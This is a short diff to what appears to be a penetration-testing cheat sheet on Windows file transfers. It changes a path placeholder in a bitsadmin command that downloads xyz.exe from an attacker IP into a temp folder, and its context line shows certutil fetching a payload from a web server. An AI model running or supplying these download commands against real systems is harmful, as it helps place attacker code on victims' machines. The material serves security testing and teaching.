@@ -144,7 +144,7 @@ certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil
 ## Bitsadmin
 
 ```powershell
-bitsadmin /transfer mydownloadjob /download /priority normal http://<attackerIP>/xyz.exe C:\\Users\\%USERNAME%\\AppData\\local\\temp\\xyz.exe
+bitsadmin /transfer mydownloadjob /download /priority normal http://<attackerIP>/xyz.exe C:\\Users\\<USER>\\AppData\\local\\temp\\xyz.exe
 ```
 
 ## References
